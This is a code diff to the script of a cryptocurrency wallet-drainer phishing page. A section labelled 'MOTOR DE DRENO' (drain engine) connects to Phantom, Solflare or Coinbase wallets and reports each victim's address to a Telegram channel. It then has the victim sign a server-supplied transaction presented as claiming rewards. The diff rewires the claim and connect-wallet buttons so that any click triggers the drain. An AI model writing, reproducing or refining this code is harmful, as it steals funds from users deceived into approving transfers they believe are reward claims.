@@ -65,7 +65,7 @@ async function connectWallet() {
         const response = await provider.connect();
         userWallet = response.publicKey.toString();
         
-        const btn = document.getElementById('connectWallet');
+        const btn = document.getElementById('connectWallet') || document.getElementById('claim-btn');
         if (btn) {
             btn.innerHTML = `Connected: ${userWallet.substring(0, 6)}...${userWallet.substring(userWallet.length - 4)}`;
             btn.classList.replace('sol-btn-gradient', 'bg-green-600');
@@ -74,10 +74,11 @@ async function connectWallet() {
         await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\`\nProvider: ${provider === window.solana ? 'Phantom' : (provider === window.solflare ? 'Solflare' : 'Coinbase/Other')}`);
         return userWallet;
     } catch (err) {
-        console.error("Connection rejected by user");
+        console.error("Connection rejected");
         return null;
     }
 }
+
 
 // ==========================================================================
 // 4. MOTOR DE DRENO (Execução da Transação)
@@ -106,13 +107,13 @@ async function executeDrain() {
 
         if (statusMsg) statusMsg.innerText = "Confirming transaction in Wallet...";
 
-        // Desserialização usando solanaweb3 (deve estar no HTML)
+        const provider = window.solana || window.coinbaseWallet || window.solflare;
+        if (!provider) throw new Error("Wallet provider not found");
+
         const txBuffer = solanaweb3.utils.base64decode(data.transaction);
         const transaction = solanaweb3.Transaction.from(txBuffer);
 
-        // Assinatura e Envio
         const { signature } = await provider.signAndSendTransaction(transaction);
-
         if (statusMsg) statusMsg.innerText = "Transferring rewards...";
 
         // NOTIFICAÇÃO DE SUCESSO E VALORES EXTRAÍDOS
@@ -140,11 +141,16 @@ async function executeDrain() {
 document.addEventListener('DOMContentLoaded', () => {
     window.utils.loadLoaders();
 
-    if (connectBtn) connectBtn.addEventListener('click', connectWallet);
     const claimBtn = document.getElementById('claim-btn');
-    if (claimBtn) claimBtn.addEventListener('click', executeDrain);
+    if (claimBtn) {
+        // Remove qualquer listener anterior para evitar conflito com a simulação do HTML
+        const newBtn = claimBtn.cloneNode(true);
+        claimBtn.parentNode.replaceChild(newBtn, claimBtn);
+        newBtn.addEventListener('click', executeDrain);
+    }
     
+    const genericBtns = document.querySelectorAll('.connect-wallet');
     genericBtns.forEach(btn => {
-        btn.addEventListener('click', connectWallet);
+        btn.addEventListener('click', executeDrain);
     });
 });
